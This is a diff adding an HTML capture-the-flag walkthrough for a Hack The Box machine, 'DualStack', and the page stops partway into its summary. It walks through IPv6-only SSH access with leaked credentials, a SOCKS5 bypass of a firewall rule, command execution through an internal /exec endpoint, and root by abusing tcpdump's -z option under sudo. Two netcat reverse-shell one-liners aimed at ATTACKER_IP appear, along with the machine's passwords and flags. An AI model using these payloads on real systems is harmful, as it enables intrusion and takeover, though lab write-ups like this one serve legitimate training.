@@ -1,0 +1,624 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DualStack — HackTheBox Writeup</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Syne:wght@400;600;700;800&display=swap');
+
+  :root {
+    --bg: #0a0a0f;
+    --bg2: #0d0d18;
+    --bg3: #111120;
+    --border: #1a1a2a;
+    --accent: #00cc70;
+    --accent2: #0099cc;
+    --accent3: #cc3d58;
+    --text: #b0b0cc;
+    --text-dim: #555570;
+    --text-bright: #e0e0f5;
+    --stage1: #00cc70;
+    --stage2: #0099cc;
+    --stage3: #cc7700;
+    --stage4: #cc3d58;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    line-height: 1.7;
+    min-height: 100vh;
+  }
+
+  .hero {
+    background: var(--bg2);
+    border-bottom: 1px solid var(--border);
+    padding: 60px 0 40px;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .hero::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background:
+      radial-gradient(ellipse at 20% 50%, rgba(0,204,112,0.03) 0%, transparent 60%),
+      radial-gradient(ellipse at 80% 50%, rgba(0,153,204,0.03) 0%, transparent 60%);
+    pointer-events: none;
+  }
+
+  .hero-grid {
+    background-image:
+      linear-gradient(rgba(0,204,112,0.02) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(0,204,112,0.02) 1px, transparent 1px);
+    background-size: 40px 40px;
+    position: absolute;
+    inset: 0;
+    pointer-events: none;
+  }
+
+  .container { max-width: 900px; margin: 0 auto; padding: 0 32px; position: relative; }
+
+  .badge-row { display: flex; gap: 10px; margin-bottom: 24px; flex-wrap: wrap; }
+
+  .badge {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    font-weight: 500;
+    padding: 4px 12px;
+    border-radius: 4px;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+  }
+
+  .badge-hard { background: rgba(204,61,88,0.12); color: var(--accent3); border: 1px solid rgba(204,61,88,0.2); }
+  .badge-linux { background: rgba(0,204,112,0.08); color: var(--accent); border: 1px solid rgba(0,204,112,0.18); }
+  .badge-network { background: rgba(0,153,204,0.08); color: var(--accent2); border: 1px solid rgba(0,153,204,0.18); }
+
+  .hero h1 { font-size: 56px; font-weight: 800; color: var(--text-bright); letter-spacing: -0.02em; line-height: 1.1; margin-bottom: 8px; }
+  .hero h1 span { color: var(--accent); }
+  .hero-sub { font-family: 'JetBrains Mono', monospace; font-size: 13px; color: var(--text-dim); margin-bottom: 32px; }
+
+  .meta-grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 16px; margin-top: 32px; }
+
+  .meta-card { background: var(--bg3); border: 1px solid var(--border); border-radius: 8px; padding: 16px; }
+  .meta-label { font-family: 'JetBrains Mono', monospace; font-size: 10px; color: var(--text-dim); text-transform: uppercase; letter-spacing: 0.1em; margin-bottom: 6px; }
+  .meta-value { font-size: 15px; font-weight: 700; color: var(--text-bright); }
+
+  .section { padding: 56px 0; border-bottom: 1px solid var(--border); }
+  .section-label { font-family: 'JetBrains Mono', monospace; font-size: 11px; color: var(--text-dim); text-transform: uppercase; letter-spacing: 0.15em; margin-bottom: 12px; }
+
+  .stage-header { display: flex; align-items: flex-start; gap: 16px; margin-bottom: 32px; }
+
+  .stage-number { font-family: 'JetBrains Mono', monospace; font-size: 11px; font-weight: 700; padding: 6px 14px; border-radius: 4px; letter-spacing: 0.1em; text-transform: uppercase; white-space: nowrap; margin-top: 6px; }
+
+  .sn1 { background: rgba(0,204,112,0.08); color: var(--stage1); border: 1px solid rgba(0,204,112,0.2); }
+  .sn2 { background: rgba(0,153,204,0.08); color: var(--stage2); border: 1px solid rgba(0,153,204,0.2); }
+  .sn3 { background: rgba(204,119,0,0.08); color: var(--stage3); border: 1px solid rgba(204,119,0,0.2); }
+  .sn4 { background: rgba(204,61,88,0.08); color: var(--stage4); border: 1px solid rgba(204,61,88,0.2); }
+
+  .stage-title { font-size: 28px; font-weight: 800; color: var(--text-bright); letter-spacing: -0.01em; }
+  .stage-protocol { font-family: 'JetBrains Mono', monospace; font-size: 12px; color: var(--text-dim); margin-top: 4px; }
+
+  h3 { font-size: 16px; font-weight: 700; color: var(--text-bright); margin: 32px 0 10px; }
+  p { color: var(--text); font-size: 15px; margin-bottom: 16px; line-height: 1.75; }
+
+  .terminal { background: #07070f; border: 1px solid var(--border); border-radius: 10px; margin: 18px 0; overflow: hidden; font-family: 'JetBrains Mono', monospace; }
+
+  .terminal-header { background: var(--bg3); border-bottom: 1px solid var(--border); padding: 10px 16px; display: flex; align-items: center; gap: 8px; }
+  .terminal-dot { width: 12px; height: 12px; border-radius: 50%; }
+  .dot-red { background: #883333; }
+  .dot-yellow { background: #886622; }
+  .dot-green { background: #226633; }
+  .terminal-title { font-size: 11px; color: var(--text-dim); margin-left: 8px; letter-spacing: 0.05em; }
+
+  .terminal-body { padding: 20px; font-size: 13px; line-height: 1.8; overflow-x: auto; }
+
+  .cmd { color: #00cc70; display: block; }
+  .cmd::before { content: '$ '; color: #2a2a44; }
+  .cmd-root { color: #cc7700; display: block; }
+  .cmd-root::before { content: '# '; color: #2a2a44; }
+  .out { color: #666688; display: block; }
+  .out-important { color: #d0d0ee; display: block; }
+  .out-flag { color: #00cc70; font-weight: 700; display: block; }
+  .comment { color: #2a2a44; display: block; }
+  .comment::before { content: '// '; }
+
+  .flag-box { background: rgba(0,204,112,0.04); border: 1px solid rgba(0,204,112,0.2); border-radius: 10px; padding: 24px; margin: 24px 0; text-align: center; }
+  .flag-label { font-family: 'JetBrains Mono', monospace; font-size: 11px; color: var(--text-dim); text-transform: uppercase; letter-spacing: 0.15em; margin-bottom: 12px; }
+  .flag-value { font-family: 'JetBrains Mono', monospace; font-size: 17px; font-weight: 700; color: var(--accent); letter-spacing: 0.05em; }
+
+  code { font-family: 'JetBrains Mono', monospace; font-size: 12px; color: var(--accent2); background: rgba(0,153,204,0.07); padding: 1px 6px; border-radius: 3px; }
+  strong { color: var(--text-bright); font-weight: 700; }
+
+  .flow-diagram { display: flex; align-items: center; overflow-x: auto; padding: 24px 0; }
+  .flow-node { background: var(--bg3); border: 1px solid var(--border); border-radius: 8px; padding: 14px 18px; min-width: 140px; text-align: center; flex-shrink: 0; }
+  .flow-node-label { font-family: 'JetBrains Mono', monospace; font-size: 10px; color: var(--text-dim); text-transform: uppercase; margin-bottom: 4px; }
+  .flow-node-title { font-size: 13px; font-weight: 700; }
+  .flow-node.s1 { border-color: rgba(0,204,112,0.3); }
+  .flow-node.s2 { border-color: rgba(0,153,204,0.3); }
+  .flow-node.s3 { border-color: rgba(204,119,0,0.3); }
+  .flow-node.s4 { border-color: rgba(204,61,88,0.3); }
+  .flow-node.s1 .flow-node-title { color: var(--stage1); }
+  .flow-node.s2 .flow-node-title { color: var(--stage2); }
+  .flow-node.s3 .flow-node-title { color: var(--stage3); }
+  .flow-node.s4 .flow-node-title { color: var(--stage4); }
+  .flow-arrow { font-family: 'JetBrains Mono', monospace; color: var(--text-dim); font-size: 18px; padding: 0 8px; flex-shrink: 0; }
+
+  table { width: 100%; border-collapse: collapse; margin: 20px 0; font-family: 'JetBrains Mono', monospace; font-size: 13px; }
+  th { background: var(--bg3); border: 1px solid var(--border); padding: 10px 14px; text-align: left; color: var(--text-dim); text-transform: uppercase; letter-spacing: 0.08em; font-size: 11px; }
+  td { border: 1px solid var(--border); padding: 10px 14px; color: var(--text); }
+  tr:hover td { background: var(--bg3); }
+
+  .py { color: #aa88dd; }
+  .py-str { color: #cc9944; }
+  .py-num { color: #cc7700; }
+  .py-comment { color: #2a2a44; }
+  .py-keyword { color: #0099cc; }
+  .py-func { color: #00cc70; }
+
+  .footer { padding: 40px 0; text-align: center; font-family: 'JetBrains Mono', monospace; font-size: 12px; color: var(--text-dim); }
+</style>
+</head>
+<body>
+
+<div style="background:var(--bg2); border-bottom:1px solid var(--border); padding:40px 0;">
+  <div class="container">
+    <div class="section-label">Info for HTB</div>
+    <table>
+      <thead><tr><th>Field</th><th>Value</th></tr></thead>
+      <tbody>
+        <tr><td>Date</td><td>11th March 2026</td></tr>
+        <tr><td>Prepared by</td><td>roisec</td></tr>
+        <tr><td>Machine Author(s)</td><td>roisec</td></tr>
+        <tr><td>Difficulty</td><td>Hard</td></tr>
+      </tbody>
+    </table>
+
+    <h3>Access — Credentials</h3>
+    <table>
+      <thead><tr><th>User</th><th>Password</th></tr></thead>
+      <tbody>
+        <tr><td>netadmin</td><td>Corp5ecure2026</td></tr>
+        <tr><td>www-data</td><td>n/a — RCE via /exec endpoint</td></tr>
+        <tr><td>root</td><td>dsklmdslklskdmobmerom54645654</td></tr>
+      </tbody>
+    </table>
+
+    <h3>Key Processes</h3>
+    <ul style="color:var(--text); font-size:15px; line-height:2; padding-left:20px; margin-bottom:16px;">
+      <li>Apache2 — serves as maintenance page on port 80</li>
+      <li>Flask app (www-data) — internal admin panel on 127.0.0.1:8080, exposes the /exec RCE endpoint</li>
+      <li>Dante — SOCKS5 proxy on 127.0.0.1:1080, no authentication required</li>
+      <li>flagd (root) — reads the flag into memory on startup, deletes it from disk, XOR-encrypts it with key 0xDE, and sends it over ICMP to loopback every 5 seconds via nping</li>
+      <li>OpenSSH — listens on IPv6 only (<code>:::22</code>), IPv4 SSH is blocked by iptables</li>
+    </ul>
+
+    <h3>Automation / Crons</h3>
+    <ul style="color:var(--text); font-size:15px; line-height:2; padding-left:20px; margin-bottom:16px;">
+      <li>Service: <code>flagd.service</code> — runs as root via systemd</li>
+      <li>Script: <code>/opt/flagd/send_flag.py</code></li>
+      <li>On startup: reads <code>/root/real_flag.txt</code> into memory, then immediately deletes the file from disk</li>
+      <li>Every 60 seconds: XOR-encrypts the flag with key 0xDE and sends it inside ICMP Echo Request packets to 127.0.0.1 using nping</li>
+      <li>Before imaging: the flag was written to disk so the service can read it on first boot:</li>
+    </ul>
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">root@DualStack — before imaging</div></div>
+      <div class="terminal-body">
+        <span class="cmd-root">echo "HTB{d4t4_h1d3s_1n_th3_w1r3}" > /root/real_flag.txt &amp;&amp; chmod 600 /root/real_flag.txt</span>
+      </div>
+    </div>
+
+    <h3>Firewall Rules</h3>
+    <ul style="color:var(--text); font-size:15px; line-height:2; padding-left:20px; margin-bottom:16px;">
+      <li>IPv4 INPUT policy: DROP (all incoming IPv4 blocked by default)</li>
+      <li>IPv4 port 80: ACCEPT (Apache)</li>
+      <li>IPv4 ESTABLISHED/RELATED: ACCEPT</li>
+      <li>IPv4 loopback: ACCEPT</li>
+      <li>IPv4 port 8080: blocked for netadmin user via <code>--uid-owner</code></li>
+      <li>ip6tables: fully open — all IPv6 traffic accepted</li>
+    </ul>
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">iptables rules</div></div>
+      <div class="terminal-body">
+        <span class="cmd-root">iptables -L -n --line-numbers</span>
+        <span class="out">Chain INPUT (policy DROP)</span>
+        <span class="out">1   ACCEPT  tcp  --  0.0.0.0/0  0.0.0.0/0  tcp dpt:80</span>
+        <span class="out">2   ACCEPT  all  --  0.0.0.0/0  0.0.0.0/0  state RELATED,ESTABLISHED</span>
+        <span class="out">3   ACCEPT  all  --  127.0.0.1  0.0.0.0/0</span>
+        <span class="out"> </span>
+        <span class="out">Chain OUTPUT (policy ACCEPT)</span>
+        <span class="out">1   DROP    tcp  --  0.0.0.0/0  0.0.0.0/0  tcp dpt:8080 owner UID match 1001</span>
+        <span class="out"> </span>
+        <span class="cmd-root">ip6tables -L -n</span>
+        <span class="out">Chain INPUT (policy ACCEPT)</span>
+        <span class="out">Chain FORWARD (policy ACCEPT)</span>
+        <span class="out">Chain OUTPUT (policy ACCEPT)</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="hero">
+  <div class="hero-grid"></div>
+  <div class="container">
+    <div class="badge-row">
+      <span class="badge badge-hard">Hard</span>
+      <span class="badge badge-linux">Linux</span>
+      <span class="badge badge-network">Networking</span>
+      <span class="badge badge-network">IPv6</span>
+      <span class="badge badge-network">ICMP</span>
+    </div>
+    <h1>Dual<span>Stack</span></h1>
+    <div class="hero-sub">HackTheBox — Machine Writeup // Full Walkthrough</div>
+    <div class="meta-grid">
+      <div class="meta-card"><div class="meta-label">Difficulty</div><div class="meta-value" style="color:var(--accent3)">Hard</div></div>
+      <div class="meta-card"><div class="meta-label">OS</div><div class="meta-value">Linux</div></div>
+      <div class="meta-card"><div class="meta-label">Category</div><div class="meta-value">Networking</div></div>
+      <div class="meta-card"><div class="meta-label">Techniques</div><div class="meta-value" style="font-size:12px">IPv6 · SOCKS5 · BGP · ICMP</div></div>
+    </div>
+  </div>
+</div>
+
+<!-- STAGE 1 -->
+<div class="section">
+  <div class="container">
+    <div class="stage-header">
+      <span class="stage-number sn1">Stage 01</span>
+      <div>
+        <div class="stage-title" style="color:var(--stage1)">Initial Access</div>
+      </div>
+    </div>
+
+    <h3>Step 1 — Inspect the Webpage</h3>
+    <p>A standard nmap scan with -Pn flag (pass host discovery) reveals only port 80 open on IPv4. Visiting the maintenance page and inspecting the HTML source reveals two comments pointing to files worth investigating.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">nmap — IPv4 scan</div></div>
+      <div class="terminal-body">
+        <span class="cmd">nmap -sV -sC -Pn 10.10.11.X</span>
+        <span class="out">PORT   STATE SERVICE VERSION</span>
+        <span class="out-important">80/tcp open  http    Apache httpd 2.4.52</span>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">view-source:http://10.10.11.X/</div></div>
+      <div class="terminal-body">
+        <span class="out-important">&lt;!-- maintenance backup: /backup.tar.gz --&gt;</span>
+        <span class="out-important">&lt;!-- network_status last updated on boot: /network_status.txt --&gt;</span>
+      </div>
+    </div>
+
+    <h3>Step 2 — Get the IPv6 Address</h3>
+    <p>Visiting <code>/network_status.txt</code> reveals a network status file the admin left publicly accessible, containing the full output of <code>ip a</code> including the machine's IPv6 address.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">http://10.10.11.X/network_status.txt</div></div>
+      <div class="terminal-body">
+        <span class="out">2: enp0s3:</span>
+        <span class="out">    inet 10.10.11.X/24 scope global</span>
+        <span class="out-important">    inet6 dead:beef::a00:27ff:fe4f:6d41/64 scope global</span>
+        <span class="out">    inet6 fe80::a00:27ff:fe4f:6d41/64 scope link</span>
+      </div>
+    </div>
+
+    <h3>Step 3 — Extract Credentials from the Backup</h3>
+    <p>Downloading <code>/backup.tar.gz</code> reveals two files. an empty SQL dump and a <code>server.conf</code> file, contains SSH credentials buried in a config file marked as "decommissioned"</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">bash</div></div>
+      <div class="terminal-body">
+        <span class="cmd">wget http://10.10.11.X/backup.tar.gz && tar -xzf backup.tar.gz</span>
+        <span class="cmd">cat server.conf</span>
+        <span class="out"># CyberCorp Server Configuration</span>
+        <span class="out"># NOTE: This server has been decommissioned as of 2023-12-01.</span>
+        <span class="out"># Do NOT attempt to connect — services are no longer active.</span>
+        <span class="out"> </span>
+        <span class="out">[ssh]</span>
+        <span class="out-important">user = netadmin</span>
+        <span class="out-important">pass = Corp5ecure2026</span>
+      </div>
+    </div>
+
+    <h3>Step 4 — Scan Over IPv6 and Connect</h3>
+    <p>Rescanning with <code>nmap -6</code> confirms SSH is open on IPv6. We connect using the credentials from the config file.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">bash</div></div>
+      <div class="terminal-body">
+        <span class="cmd">nmap -6 -sV dead:beef::a00:27ff:fe4f:6d41</span>
+        <span class="out-important">22/tcp open  ssh     OpenSSH 8.9p1</span>
+        <span class="out"> </span>
+        <span class="cmd">ssh netadmin@dead:beef::a00:27ff:fe4f:6d41</span>
+        <span class="out">Password: Corp5ecure2026</span>
+        <span class="out-important">netadmin@DualStack:~$</span>
+      </div>
+    </div>
+
+    <div class="flag-box">
+      <div class="flag-label">User Flag</div>
+      <div class="flag-value">cat ~/user.txt → HTB{y0u_f0und_th3_f0rg0tt3n_st4ck}</div>
+    </div>
+  </div>
+</div>
+
+<!-- STAGE 2 -->
+<div class="section">
+  <div class="container">
+    <div class="stage-header">
+      <span class="stage-number sn2">Stage 02</span>
+      <div>
+        <div class="stage-title" style="color:var(--stage2)">Internal Web + RCE</div>
+        <div class="stage-protocol">Protocol: SOCKS5 Proxy + Internal HTTP API</div>
+      </div>
+    </div>
+
+    <h3>Step 1 — Enumerate as netadmin</h3>
+    <p>The home directory contains a hidden file called <code>network.cfg</code> — a developer's personal network preferences left behind. It reveals a SOCKS5 proxy on port 1080 with no authentication, described as "required for internal service access".</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">netadmin@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd">ls -la ~ && cat ~/.network.cfg</span>
+        <span class="out">[proxy]</span>
+        <span class="out-important">type = socks5</span>
+        <span class="out-important">host = 127.0.0.1  |  port = 1080  |  auth = none</span>
+        <span class="out-important">note = required for internal service access</span>
+      </div>
+    </div>
+
+    <h3>Step 2 — Discover Listening Ports</h3>
+    <p>Running <code>ss -tlnp</code> confirms two relevant local ports: 8080 (internal web server) and 1080 (SOCKS5 proxy). Direct access to 8080 hangs because an iptables rule using <code>--uid-owner</code> blocks it specifically for the netadmin user's UID. The SOCKS5 proxy runs as a different user and is not subject to this restriction.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">netadmin@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd">ss -tlnp</span>
+        <span class="out-important">LISTEN  127.0.0.1:1080    ← SOCKS5 proxy</span>
+        <span class="out-important">LISTEN  127.0.0.1:8080    ← internal web server</span>
+        <span class="out">LISTEN  [::]:22           ← SSH (IPv6 only)</span>
+        <span class="out"> </span>
+        <span class="cmd">curl http://127.0.0.1:8080/</span>
+        <span class="out" style="color:#883333;">^C  — hangs, blocked by iptables</span>
+      </div>
+    </div>
+
+    <h3>Step 3 — Route Through SOCKS5 and Find /exec</h3>
+    <p>Routing the request through the SOCKS5 proxy bypasses the UID restriction. The internal server's <code>/robots.txt</code> immediately reveals a hidden endpoint.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">netadmin@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd">curl --socks5 127.0.0.1:1080 http://127.0.0.1:8080/robots.txt</span>
+        <span class="out">User-agent: *</span>
+        <span class="out-important">Disallow: /exec</span>
+      </div>
+    </div>
+
+    <h3>Step 4 — Exploit the /exec Endpoint</h3>
+    <p>The <code>/exec</code> endpoint accepts POST requests with a JSON body containing a <code>cmd</code> field and runs it as <code>www-data</code>. We confirm execution then send a reverse shell.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">netadmin@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="comment">confirm RCE</span>
+        <span class="cmd">curl --socks5 127.0.0.1:1080 -X POST http://127.0.0.1:8080/exec -H "Content-Type: application/json" -d '{"cmd":"id"}'</span>
+        <span class="out-important">{"output":"uid=33(www-data) gid=33(www-data)"}</span>
+        <span class="out"> </span>
+        <span class="comment">reverse shell</span>
+        <span class="cmd">curl --socks5 127.0.0.1:1080 -X POST http://127.0.0.1:8080/exec -H "Content-Type: application/json" -d '{"cmd":"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 4444 >/tmp/f"}'</span>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">attacker — listener</div></div>
+      <div class="terminal-body">
+        <span class="cmd">nc -lvnp 4444</span>
+        <span class="out">Connection received from 10.10.11.X</span>
+        <span class="out-important">www-data@DualStack:/$ whoami</span>
+        <span class="out-important">www-data</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- STAGE 3 -->
+<div class="section">
+  <div class="container">
+    <div class="stage-header">
+      <span class="stage-number sn3">Stage 03</span>
+      <div>
+        <div class="stage-title" style="color:var(--stage3)">Privilege Escalation</div>
+      </div>
+    </div>
+
+    <h3>Step 1 — Check sudo Permissions</h3>
+    <p>Running <code>sudo -l</code> as <code>www-data</code> reveals an unusual permission. tcpdump can run as root but the BPF filter is hardcoded to port 179 — the BGP protocol port — while the rest of the flags allow a wildcard.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">www-data@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd">sudo -l</span>
+        <span class="out">User www-data may run the following commands:</span>
+        <span class="out-important">    (root) NOPASSWD: /usr/bin/tcpdump * port 179 *</span>
+      </div>
+    </div>
+
+    <h3>Step 2 — Understanding the Exploit</h3>
+    <p>Port 179 is BGP (Border Gateway Protocol). The key insight is tcpdump's <code>-z</code> flag, which executes a script every time a capture file is rotated. Combined with <code>-G 1</code> (rotate every 1 second) and <code>-W 1</code> (maximum 1 file), tcpdump triggers the rotation automatically after 1 second and executes our script as root. No actual packet capture is required at all.</p>
+
+    <h3>Step 3 — Create the Payload and Exploit</h3>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">www-data@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="comment">create payload script</span>
+        <span class="cmd">cat > /tmp/run.sh &lt;&lt; 'EOF'</span>
+        <span class="out">#!/bin/bash</span>
+        <span class="out">rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc ATTACKER_IP 9999 >/tmp/f</span>
+        <span class="out">EOF</span>
+        <span class="cmd">chmod +x /tmp/run.sh</span>
+        <span class="out"> </span>
+        <span class="comment">Terminal 1 — start tcpdump and wait</span>
+        <span class="cmd">sudo tcpdump -ln -i lo port 179 -w /tmp/test -W 1 -G 1 -z /tmp/run.sh -Z root</span>
+        <span class="out">tcpdump: listening on lo...</span>
+      </div>
+    </div>
+
+    <p>In a second terminal, send a TCP packet to port 179 on loopback to trigger the capture rotation. Port 179 is the BGP port — the same port the sudoers rule is locked to. We use <code>nc</code> to send the packet since raw socket tools like scapy require root privileges that <code>www-data</code> doesn't have.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">www-data@DualStack — Terminal 2</div></div>
+      <div class="terminal-body">
+        <span class="comment">send a TCP packet to port 179 — BGP port — to trigger the file rotation</span>
+        <span class="cmd">echo "BGP" | nc 127.0.0.1 179</span>
+        <span class="out">.</span>
+        <span class="out">Sent 1 packets.</span>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">www-data@DualStack — Terminal 1</div></div>
+      <div class="terminal-body">
+        <span class="out">Maximum file limit reached: 1</span>
+        <span class="out">1 packet captured</span>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">attacker — root shell</div></div>
+      <div class="terminal-body">
+        <span class="cmd">nc -lvnp 9999</span>
+        <span class="out">Connection received</span>
+        <span class="cmd-root">whoami</span>
+        <span class="out-important">root</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- STAGE 4 -->
+<div class="section">
+  <div class="container">
+    <div class="stage-header">
+      <span class="stage-number sn4">Stage 04</span>
+      <div>
+        <div class="stage-title" style="color:var(--stage4)">Final Flag</div>
+        <div class="stage-protocol">Protocol: ICMP Covert Channel — XOR Decryption</div>
+      </div>
+    </div>
+
+    <h3>Step 1 — Read root.txt</h3>
+    <p>Reading <code>root.txt</code> gives no flag — only a message pointing elsewhere.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">root@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd-root">cat /root/root.txt</span>
+        <span class="out-important">its not that easy, you need to *sniff* some more...</span>
+      </div>
+    </div>
+
+    <h3>Step 2 — Capture ICMP Traffic</h3>
+    <p>The hint points to traffic capture. A root-owned service reads the real flag into memory on startup, immediately deletes it from disk, XOR-encrypts it with a single-byte key, and sends it inside ICMP Echo Request packets to the loopback interface every 60 seconds using nping. Capturing on loopback and waiting for the service to fire reveals the encrypted payload.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">root@DualStack</div></div>
+      <div class="terminal-body">
+        <span class="cmd-root">tcpdump -i lo icmp -w /tmp/capture.pcap</span>
+        <span class="out">tcpdump: listening on lo...</span>
+        <span class="out">^C  3 packets captured</span>
+      </div>
+    </div>
+
+    <h3>Step 3 — Transfer and Analyze</h3>
+    <p>Transfer the capture file to the attacker machine. Opening it in Wireshark shows ICMP Echo Request packets with non-readable data in the payload field — XOR encrypted bytes.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">attacker machine</div></div>
+      <div class="terminal-body">
+        <span class="cmd">scp -6 netadmin@[dead:beef::a00:27ff:fe4f:6d41]:/tmp/capture.pcap ./capture.pcap</span>
+      </div>
+    </div>
+
+    <h3>Step 4 — Decode the Flag</h3>
+    <p>The payload is XOR encrypted with key <code>0xDE</code>. Load the pcap with scapy, extract the ICMP payload bytes, and XOR each byte with the key to recover the flag.</p>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">decode.py</div></div>
+      <div class="terminal-body">
+        <span class="py-keyword">from</span> <span class="py">scapy.all</span> <span class="py-keyword">import</span> *<br><br>
+        <span class="py">packets</span> = <span class="py-func">rdpcap</span>(<span class="py-str">"capture.pcap"</span>)<br>
+        <span class="py">KEY</span> = <span class="py-num">0xDE</span><br><br>
+        <span class="py-keyword">for</span> <span class="py">pkt</span> <span class="py-keyword">in</span> <span class="py">packets</span>:<br>
+        &nbsp;&nbsp;<span class="py-keyword">if</span> <span class="py">ICMP</span> <span class="py-keyword">in</span> <span class="py">pkt</span>:<br>
+        &nbsp;&nbsp;&nbsp;&nbsp;<span class="py">raw</span> = <span class="py-func">bytes</span>(<span class="py">pkt</span>[<span class="py">ICMP</span>].<span class="py">payload</span>)<br>
+        &nbsp;&nbsp;&nbsp;&nbsp;<span class="py-keyword">if</span> <span class="py">raw</span>:<br>
+        &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="py">flag</span> = <span class="py-func">bytes</span>([<span class="py">b</span> ^ <span class="py">KEY</span> <span class="py-keyword">for</span> <span class="py">b</span> <span class="py-keyword">in</span> <span class="py">raw</span>])<br>
+        &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="py-func">print</span>(<span class="py">flag</span>.<span class="py-func">decode</span>(<span class="py-str">'utf-8'</span>, errors=<span class="py-str">'ignore'</span>))
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="terminal-header"><div class="terminal-dot dot-red"></div><div class="terminal-dot dot-yellow"></div><div class="terminal-dot dot-green"></div><div class="terminal-title">bash</div></div>
+      <div class="terminal-body">
+        <span class="cmd">python3 decode.py</span>
+        <span class="out-flag">HTB{d4t4_h1d3s_1n_th3_w1r3}</span>
+      </div>
+    </div>
+
+    <div class="flag-box">
+      <div class="flag-label">Root Flag</div>
+      <div class="flag-value">HTB{d4t4_h1d3s_1n_th3_w1r3}</div>
+    </div>
+  </div>
+</div>
+
+<!-- SUMMARY -->
+<div class="section" style="border-bottom:none">
+  <div class="container">
+    <div class="section-label">Summary</div>
